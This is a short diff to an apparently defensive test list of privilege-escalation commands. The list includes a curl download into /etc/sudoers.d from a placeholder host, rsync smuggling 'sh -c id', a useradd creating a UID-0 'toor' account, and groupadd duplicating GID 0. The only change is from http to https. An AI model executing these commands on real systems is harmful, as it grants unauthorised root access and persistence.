@@ -100,7 +100,7 @@ COMMON = [
     *_everywhere("su", "-"),
     *_everywhere("systemd-run", "/bin/sh"),
     *_everywhere("rsync", "-e", "sh -c id", "x:", "/tmp"),
-    *_everywhere("curl", "-o", "/etc/sudoers.d/zz", "http://x/"),
+    *_everywhere("curl", "-o", "/etc/sudoers.d/zz", "https://x/"),
     *_everywhere("useradd", "-o", "-u", "0", "toor"),
     *_everywhere("groupadd", "-o", "-g", "0", "-p", "x", "g0"),
     *_everywhere("groupadd", "-g", "6", "-o", "-U", "sysmanage-agent", "disk2"),
